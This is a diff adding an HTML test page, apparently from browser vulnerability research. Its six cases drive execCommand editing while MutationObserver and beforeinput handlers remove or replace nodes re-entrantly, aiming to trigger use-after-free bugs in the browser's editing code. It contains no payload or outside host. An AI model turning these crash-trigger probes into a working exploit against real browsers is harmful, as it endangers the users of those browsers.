@@ -1,0 +1,426 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S23</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S23: Editing UAF — execCommand + MutationObserver re-entrancy</h2>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: insertHTML + MO</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: delete + beforeinput</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: formatBlock + MO</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: undo + Selection</button>
+<button id="b5" onclick="testE()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">E: insertHTML nested</button>
+<button id="b6" onclick="testF()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">F: paste + Range</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:60vh;overflow-y:auto"></div>
+<div id="target" style="position:absolute;left:-9999px;top:0;width:500px;height:200px;overflow:hidden"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+
+// === A: execCommand('insertHTML') + MutationObserver re-entrancy ===
+function testA(){
+  L("=== S23-A: insertHTML + MutationObserver ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<p id='p1'>Hello</p><p id='p2'>World</p><p id='p3'>Test</p>";
+  t.appendChild(div);
+  div.focus();
+
+  var mutCount=0;
+  var mo=new MutationObserver(function(records){
+    mutCount++;
+    if(mutCount<=3){
+      try{
+        // Re-entrant DOM modification during editing
+        var p2=div.querySelector("#p2");
+        if(p2){
+          // Remove node that editing code might still reference
+          p2.parentNode.removeChild(p2);
+          L("A: MO removed p2 at mutation "+mutCount);
+
+          // Force layout during editing
+          void div.offsetHeight;
+
+          // Insert new content
+          var span=document.createElement("span");
+          span.id="injected"+mutCount;
+          span.textContent="INJECTED";
+          div.appendChild(span);
+        }
+      }catch(e){L("A: MO err: "+e.message);}
+    }
+  });
+  mo.observe(div, {childList:true, subtree:true, characterData:true});
+
+  // Set selection to p1
+  try{
+    var sel=window.getSelection();
+    var p1=div.querySelector("#p1");
+    if(p1 && p1.firstChild){
+      var range=document.createRange();
+      range.setStart(p1.firstChild, 0);
+      range.setEnd(p1.firstChild, 5);
+      sel.removeAllRanges();
+      sel.addRange(range);
+      L("A: selection set to p1 text");
+
+      // insertHTML — triggers MO which removes p2
+      document.execCommand("insertHTML", false, "<b>REPLACED</b><div>NEW</div>");
+      L("A: insertHTML done, mutCount="+mutCount);
+    }
+  }catch(e){L("A: "+e.message);}
+
+  // Force more layouts
+  void div.offsetHeight;
+
+  // Try to access selection after mutations
+  try{
+    var sel2=window.getSelection();
+    L("A: sel after: rangeCount="+sel2.rangeCount);
+    if(sel2.rangeCount>0){
+      var r=sel2.getRangeAt(0);
+      L("A: range: "+r.startContainer.nodeName+"["+r.startOffset+"].."+r.endContainer.nodeName+"["+r.endOffset+"]");
+    }
+  }catch(e){L("A: sel read err: "+e.message);}
+
+  mo.disconnect();
+  L("A: mutCount="+mutCount);
+  L("=== S23-A DONE ===");
+}
+
+// === B: delete + beforeinput handler modifies DOM ===
+function testB(){
+  L("=== S23-B: delete + beforeinput ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<p>AAAA</p><p>BBBB</p><p>CCCC</p><p>DDDD</p><p>EEEE</p>";
+  t.appendChild(div);
+  div.focus();
+
+  var biCount=0;
+  div.addEventListener("beforeinput", function(e){
+    biCount++;
+    L("B: beforeinput type="+e.inputType+" #"+biCount);
+    if(biCount<=3){
+      try{
+        // During delete, re-enter with another editing command
+        var ps=div.querySelectorAll("p");
+        if(ps.length>2){
+          // Remove last paragraph
+          ps[ps.length-1].parentNode.removeChild(ps[ps.length-1]);
+          L("B: removed last p in beforeinput");
+        }
+        // Execute another command re-entrantly
+        try{
+          document.execCommand("bold", false, null);
+          L("B: re-entrant bold OK");
+        }catch(e2){L("B: re-entrant bold err: "+e2.message);}
+      }catch(e2){L("B: beforeinput handler err: "+e2.message);}
+    }
+  });
+
+  // Set selection spanning multiple paragraphs
+  try{
+    var sel=window.getSelection();
+    var ps=div.querySelectorAll("p");
+    if(ps.length>=3){
+      var range=document.createRange();
+      range.setStart(ps[0].firstChild, 2);
+      range.setEnd(ps[2].firstChild, 2);
+      sel.removeAllRanges();
+      sel.addRange(range);
+      L("B: selection spans 3 paragraphs");
+
+      // Delete selection — triggers beforeinput
+      document.execCommand("delete", false, null);
+      L("B: delete done, biCount="+biCount);
+    }
+  }catch(e){L("B: "+e.message);}
+
+  void div.offsetHeight;
+  L("B: innerHTML after: "+div.innerHTML.substring(0,200));
+  L("=== S23-B DONE ===");
+}
+
+// === C: formatBlock + MutationObserver replaces target ===
+function testC(){
+  L("=== S23-C: formatBlock + MO ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<p id='fmt1'>Format me</p><p id='fmt2'>And me</p>";
+  t.appendChild(div);
+  div.focus();
+
+  var triggered=false;
+  var mo=new MutationObserver(function(records){
+    if(!triggered){
+      triggered=true;
+      try{
+        // Replace the node being formatted
+        var fmt1=document.getElementById("fmt1");
+        if(fmt1){
+          var replacement=document.createElement("div");
+          replacement.innerHTML="<span>REPLACED DURING FORMAT</span>";
+          fmt1.parentNode.replaceChild(replacement, fmt1);
+          L("C: MO replaced fmt1 during formatBlock");
+          void div.offsetHeight;
+        }
+
+        // Also try another formatBlock re-entrantly
+        try{
+          document.execCommand("formatBlock", false, "<h3>");
+          L("C: re-entrant formatBlock OK");
+        }catch(e){L("C: re-entrant formatBlock: "+e.message);}
+      }catch(e){L("C: MO err: "+e.message);}
+    }
+  });
+  mo.observe(div, {childList:true, subtree:true});
+
+  try{
+    var sel=window.getSelection();
+    var fmt1=document.getElementById("fmt1");
+    if(fmt1 && fmt1.firstChild){
+      var range=document.createRange();
+      range.selectNodeContents(fmt1);
+      sel.removeAllRanges();
+      sel.addRange(range);
+
+      document.execCommand("formatBlock", false, "<h1>");
+      L("C: formatBlock done");
+    }
+  }catch(e){L("C: "+e.message);}
+
+  void div.offsetHeight;
+  mo.disconnect();
+  L("C: innerHTML: "+div.innerHTML.substring(0,200));
+  L("=== S23-C DONE ===");
+}
+
+// === D: undo + Selection manipulation ===
+function testD(){
+  L("=== S23-D: undo + Selection ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<p>Original text here</p>";
+  t.appendChild(div);
+  div.focus();
+
+  // Make several edits to build undo stack
+  try{
+    var sel=window.getSelection();
+    var p=div.querySelector("p");
+    var range=document.createRange();
+    range.selectNodeContents(p);
+    sel.removeAllRanges();
+    sel.addRange(range);
+
+    // Edit 1
+    document.execCommand("insertText", false, "EDIT1");
+    L("D: edit1 done");
+    void div.offsetHeight;
+
+    // Edit 2
+    document.execCommand("insertHTML", false, "<b>EDIT2</b>");
+    L("D: edit2 done");
+    void div.offsetHeight;
+
+    // Edit 3: add complex structure
+    document.execCommand("insertHTML", false, "<table><tr><td>cell1</td><td>cell2</td></tr></table>");
+    L("D: edit3 (table) done");
+    void div.offsetHeight;
+
+    // Now set up MO for undo
+    var undoCount=0;
+    var mo=new MutationObserver(function(records){
+      undoCount++;
+      if(undoCount<=2){
+        try{
+          // During undo, modify DOM
+          var td=div.querySelector("td");
+          if(td){
+            td.parentNode.removeChild(td);
+            L("D: removed td during undo #"+undoCount);
+          }
+          // Try another undo re-entrantly
+          try{
+            document.execCommand("undo", false, null);
+            L("D: re-entrant undo OK");
+          }catch(e){L("D: re-entrant undo: "+e.message);}
+        }catch(e){L("D: MO during undo: "+e.message);}
+      }
+    });
+    mo.observe(div, {childList:true, subtree:true});
+
+    // Undo
+    document.execCommand("undo", false, null);
+    L("D: undo done, undoCount="+undoCount);
+
+    mo.disconnect();
+  }catch(e){L("D: "+e.message);}
+
+  L("D: innerHTML: "+div.innerHTML.substring(0,200));
+  L("=== S23-D DONE ===");
+}
+
+// === E: insertHTML with deeply nested + cross-shadow ===
+function testE(){
+  L("=== S23-E: insertHTML nested + shadow DOM ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<p>Target text</p>";
+  t.appendChild(div);
+  div.focus();
+
+  // Create shadow DOM host inside editable
+  try{
+    var host=document.createElement("div");
+    host.id="shadow-host";
+    var shadow=host.attachShadow({mode:"open"});
+    shadow.innerHTML="<slot></slot><p>Shadow content</p>";
+    div.appendChild(host);
+    host.innerHTML="<span>Slotted content</span>";
+    L("E: shadow DOM created inside contentEditable");
+    void div.offsetHeight;
+  }catch(e){L("E: shadow DOM err: "+e.message);}
+
+  // Set selection spanning into shadow DOM boundary
+  try{
+    var sel=window.getSelection();
+    var p=div.querySelector("p");
+    if(p && p.firstChild){
+      var range=document.createRange();
+      range.setStart(p.firstChild, 0);
+      // Try to extend into shadow host
+      try{
+        range.setEnd(div, div.childNodes.length);
+        sel.removeAllRanges();
+        sel.addRange(range);
+        L("E: selection spans to shadow host boundary");
+
+        // Insert complex nested HTML at shadow boundary
+        var nested="";
+        for(var i=0;i<20;i++) nested+="<div>";
+        nested+="<b>DEEP</b>";
+        for(var i=0;i<20;i++) nested+="</div>";
+
+        document.execCommand("insertHTML", false, nested);
+        L("E: insertHTML nested done");
+      }catch(e){L("E: range/insert err: "+e.message);}
+    }
+  }catch(e){L("E: "+e.message);}
+
+  void div.offsetHeight;
+
+  // Try Range operations across shadow boundary
+  try{
+    var range2=document.createRange();
+    range2.selectNodeContents(div);
+    var frag=range2.cloneContents();
+    L("E: cloneContents across shadow: childNodes="+frag.childNodes.length);
+
+    range2.deleteContents();
+    L("E: deleteContents OK, div.innerHTML='"+div.innerHTML.substring(0,100)+"'");
+  }catch(e){L("E: range ops err: "+e.message);}
+
+  L("=== S23-E DONE ===");
+}
+
+// === F: Synthetic paste + Range in beforeinput ===
+function testF(){
+  L("=== S23-F: paste + Range ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<p>Paste target <b>bold</b> text</p><p>Second paragraph</p>";
+  t.appendChild(div);
+  div.focus();
+
+  var pasteHandled=false;
+  div.addEventListener("beforeinput", function(e){
+    if(e.inputType==="insertFromPaste" && !pasteHandled){
+      pasteHandled=true;
+      L("F: beforeinput insertFromPaste caught!");
+      try{
+        // During paste, manipulate the selection
+        var sel=window.getSelection();
+        if(sel.rangeCount>0){
+          var r=sel.getRangeAt(0);
+          L("F: paste range: "+r.startContainer.nodeName+"["+r.startOffset+"]");
+
+          // Delete the bold element that paste might reference
+          var bold=div.querySelector("b");
+          if(bold){
+            bold.parentNode.removeChild(bold);
+            L("F: removed bold during paste");
+          }
+
+          // Try to collapse and expand selection
+          sel.collapseToStart();
+          sel.modify("extend", "forward", "paragraph");
+          L("F: selection modified during paste");
+        }
+      }catch(e2){L("F: paste handler err: "+e2.message);}
+    }
+  });
+
+  // Set selection
+  try{
+    var sel=window.getSelection();
+    var p=div.querySelector("p");
+    if(p && p.firstChild){
+      var range=document.createRange();
+      range.setStart(p.firstChild, 5);
+      range.setEnd(p.firstChild, 11);
+      sel.removeAllRanges();
+      sel.addRange(range);
+      L("F: selection set");
+
+      // Simulate paste via insertHTML (can't programmatically paste)
+      document.execCommand("insertHTML", false, "<i>PASTED</i>");
+      L("F: insertHTML (paste sim) done");
+    }
+  }catch(e){L("F: "+e.message);}
+
+  void div.offsetHeight;
+
+  // Also test: rapid execCommand sequence
+  L("F: rapid exec sequence...");
+  try{
+    for(var i=0;i<10;i++){
+      document.execCommand("insertText", false, "X");
+      document.execCommand("undo", false, null);
+    }
+    L("F: 10x insert+undo OK");
+
+    // Rapid formatBlock switching
+    var formats=["<p>","<h1>","<h2>","<pre>","<blockquote>","<p>"];
+    for(var i=0;i<formats.length;i++){
+      document.execCommand("formatBlock", false, formats[i]);
+    }
+    L("F: formatBlock cycle OK");
+  }catch(e){L("F: rapid err: "+e.message);}
+
+  L("F: innerHTML: "+div.innerHTML.substring(0,200));
+  L("=== S23-F DONE ===");
+}
+</script>
+</body>
+</html>
